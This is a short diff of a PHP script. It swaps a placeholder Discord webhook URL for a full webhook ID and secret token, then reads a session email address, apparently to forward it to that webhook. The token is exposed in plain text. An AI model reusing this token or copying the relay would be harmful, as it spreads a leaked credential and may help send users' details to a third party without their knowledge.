@@ -1,7 +1,7 @@
 <?php
 session_start();
 
-$webhook = 'https://discord.com/api/webhooks/TU_ID/TU_TOKEN';
+$webhook = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 if (isset($_SESSION['valid_email'])) {
     $email    = $_SESSION['valid_email'];
